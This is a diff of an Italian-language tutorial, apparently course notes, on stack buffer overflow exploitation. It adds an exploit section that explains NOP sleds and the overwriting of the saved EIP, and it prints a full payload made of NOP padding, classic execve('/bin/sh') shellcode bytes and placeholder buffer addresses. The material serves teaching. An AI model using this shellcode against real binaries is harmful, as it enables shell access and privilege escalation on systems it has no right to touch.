@@ -286,11 +286,11 @@ La soluzione è la cosiddetta tecnica Jump & Call: saltare di un certo offset ad
 ```
  
   |------- jmp OFFSET_TO_CALL
-  |        popl %ESI           <-----|    //in ESI ora c'è l'indirizzo della stringa
+  |        popl %ESI           <-----| in ESI ora c'è l'indirizzo della stringa
 1:|                                  |2:
   |                                  |
   |------> call OFFSET_TO_POP -------|
-           .string \"/bin/sh\"
+           .string \"/bin/sh\"-------> contenuto in EIP, viene pushato sullo stack 
 
 ```
 Calcolando gli offset in esadecimale, otteniamo:
@@ -309,7 +309,7 @@ movl $0x1, %eax        # 5 bytes
 movl $0x0, %ebx        # 5 bytes
 int $0x80              # 2 bytes -> tot. 42 byte  = 0x2A in hex.
 call -0x2f             # 5 bytes -> -47 in decimale, 42 + 5
-.string \"/bin/sh\"      # 8 bytes
+.string \"/bin/sh\"    # 8 bytes
 ```
 Il passaggio finale sarebbe (salvarlo come file.asm e) compilare questo codice direttamente in assembly, in modo da recuperare il codice macchina:
 ```
@@ -467,11 +467,51 @@ void main() {
 > **Nota bene**: questo codice (compilato come già detto) nelle versioni moderne di Linux **FUNZIONA** ma se viene configurato il SetUID, se lanciato la shell che spawna sarà sempre lanciata con permessi user e non root: questo perché non viene permesso il SetUID su eseguibili compilati con execstack per motivi di sicurezza.
 
 ## Fase 3: exploit
-Il codice descritto sopra è la simulazione di quello che vorremmo replicare con binari vulnerabili. Sorge quindi una domanda: a che indirizzo inizia lo stack?
+Il codice descritto sopra è la simulazione di quello che vorremmo replicare con binari vulnerabili: fornire lo shellcode come stringa di caratteri in modo da riempire il buffer con shellcode + indirizzo dell'inizio del buffer ripetuto in coda (una di queste ripretizione andrà a coincidere esattamente con EIP salvato).
+Nel codice sopra questo funziona ma eravamo a conoscenza di due dettagli fondamentali:
+- l'indirizzo dello stack pointer del `main`
+- e l'indirizzo dove è stato allocato il buffer sullo stack
+di conseguenza, era facile calcolare l'**offset** esatto in modo da far "incastrare" esattamente l'indirizzo in coda del buffer.
 
-## Metodo alternativo 1:
+Se vogliamo exploitare un binario non possiamo essere a conoscenza di questi dettagli. La soluzione è sfruttare l'istruzione `nop`: non potendo sapere esattamente quale sia l'indirizzo del buffer e di conseguenza quanto disti questo dall'indirizzo dove è salvato EIP, la soluzione è creare un codiddetto **nop padding** in testa al buffer in modo che non serva sovrascrivere in EIP _esattamente_ l'indirizzo di inizio buffer, bensì un'indirizzo "circa vicino": il program counter andrà ad eseguire le istruzioni `nop` a cascata finché non raggiungerà la prima istruzione dello shellcode. In un grafico:
+```
+INDIRIZZI ALTI
 
-## Metodo alternativo 2:
+          |----------------------| 
+----------|   IND. BUFFER        |
+|         |----------------------| <- eip
+|         |   IND. BUFFER        |
+|         |----------------------| 
+|         |          ...         |
+|         |----------------------|
+|         |       SHELLCODE      |
+|         |----------------------|
+|         |          ...         |
+|         |----------------------|     ^
+|         |       nop            |     |
+|         |----------------------|     | lettura istruzioni
+|-------->|       nop            |     |
+          |----------------------| 
+
+INDIRIZZI BASSI
+```
+Ovviamente si tratta di un metodo ad hoc per l'eseguibile da exploitare quindi le dimensioni del nop padding e l'indirizzo circa da sovrascrivere dipendono da caso per caso. Secondo comunque le assunzioni del corso, essendo disabilitato l'ASLR, l'indirizzo dell'ESP del `main` solitamente è circa lo stesso.
+
+Lo shellcode infine sarà una cosa simile:
+```
+\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x9
+0\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x9
+0\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\
+xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8
+d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\
+xff/bin/sh\xb8\xf6\xff\xbf(INDIRIZZOBUFFER)(INDIRIZZOBUFFER)...
+```
+
+## Metodo alternativo 1: variabili d'ambiente
+
+## Metodo alternativo 2: return to libc
 
 ## Mitigazioni
 
